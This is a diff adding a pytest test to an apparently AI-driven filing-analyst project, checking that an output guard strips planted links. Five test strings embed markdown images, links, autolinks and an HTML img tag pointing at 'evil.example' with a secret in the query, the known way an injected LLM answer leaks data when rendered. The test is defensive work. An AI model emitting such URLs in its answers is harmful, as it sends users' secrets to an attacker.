@@ -76,3 +76,22 @@ async def test_mcp_never_exposes_side_effect_tools(clients: dict[str, Any], prob
         "ingest_company" not in names
         and names == {"search_documents", "get_financial_fact", "ask_analyst"},
     )
+
+
+@pytest.mark.parametrize(
+    ("name", "payload"),
+    [
+        ("markdown image", "Revenue rose. ![](https://evil.example/p.png?d=SECRET)"),
+        ("markdown link", "Revenue rose. [source](https://evil.example/?d=SECRET)"),
+        ("bare URL", "Revenue rose. Details at https://evil.example/?d=SECRET"),
+        ("autolink", "Revenue rose. <https://evil.example/?d=SECRET>"),
+        ("raw HTML image", 'Revenue rose. <img src="https://evil.example/?d=SECRET">'),
+    ],
+)
+def test_answer_cannot_carry_data_out(name: str, payload: str, probe: Any) -> None:
+    """M10: an answer echoing a planted image or link would leak data when rendered. The
+    backend strips every URL; the frontend renders no images or outbound links on top."""
+    from filing_analyst.agent.guards import check_output
+
+    markdown, _ = check_output(payload)
+    assert probe("exfiltration", f"answer: {name}", "evil.example" not in markdown)
